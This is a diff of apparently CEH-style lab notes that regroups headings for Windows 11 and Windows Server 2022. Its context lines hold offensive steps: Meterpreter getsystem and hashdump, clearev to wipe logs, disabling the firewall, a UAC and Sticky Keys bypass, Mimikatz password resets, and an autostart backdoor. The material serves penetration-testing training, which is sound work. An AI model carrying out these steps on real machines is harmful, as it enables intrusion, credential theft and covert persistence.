@@ -181,7 +181,9 @@ getsystem -t 1
 getuid
 ```
 
-## Escalate Privileges using Privilege Escalation Tools and Exploit Client-Side Vulnerabilities
+## Windows 11
+
+### Escalate Privileges using Privilege Escalation Tools and Exploit Client-Side Vulnerabilities
 
 - https://github.com/AlessandroZ/BeRoot
 - https://github.com/GhostPack/Seatbelt
@@ -227,7 +229,7 @@ run post/windows/gather/smart_hashdump
 clearev
 ```
 
-## Hack a Windows Machine using Metasploit and Perform Post-Exploitation using Meterpreter
+### Hack a Windows Machine using Metasploit and Perform Post-Exploitation using Meterpreter
 
 ```bash
 # Prepare "C:\Users\Admin\Downloads\Secret.txt" with secret content on Windows 11.
@@ -306,7 +308,7 @@ netsh advfirewall set allprofiles state off
 findstr /E ".log" > log.txt
 ```
 
-## Escalate Privileges by Bypassing UAC and Exploiting Sticky Keys
+### Escalate Privileges by Bypassing UAC and Exploiting Sticky Keys
 
 ```bash
 # Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Windows.exe".
@@ -331,7 +333,7 @@ exploit
 # Use whoami in command console and check if this is Windows system account.
 ```
 
-## Escalate Privileges to Gather Hashdump using Mimikatz
+### Escalate Privileges to Gather Hashdump using Mimikatz
 
 - https://github.com/ParrotSec/mimikatz
 
@@ -357,10 +359,10 @@ password_change -u Admin -n <NTLM hash of Admin acquired in previous step> -P <N
 # Check if the change is successful?
 lsa_dump_sam
 
-# Login Windows by Admin account with new password. Remember change the password back for next lab task.
+# Login Windows 11 by Admin account with new password. Remember change the password back for next lab task.
 ```
 
-## Maintain Persistence by Abusing Boot or Logon Autostart Execution
+### Maintain Persistence by Abusing Boot or Logon Autostart Execution
 
 ```bash
 # Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "exploit.exe".
@@ -377,7 +379,9 @@ upload /home/attacker/payload.exe
 # Switch to Windows 11 and reboot. This backdoor will be reconnected every time when Windows 11 was rebooted.
 ```
 
-## Maintain Domain Persistence by Exploiting Active Directory Objects
+## Windows Server 2022
+
+### Maintain Domain Persistence by Exploiting Active Directory Objects
 
 https://github.com/PowerShellEmpire/PowerTools
 
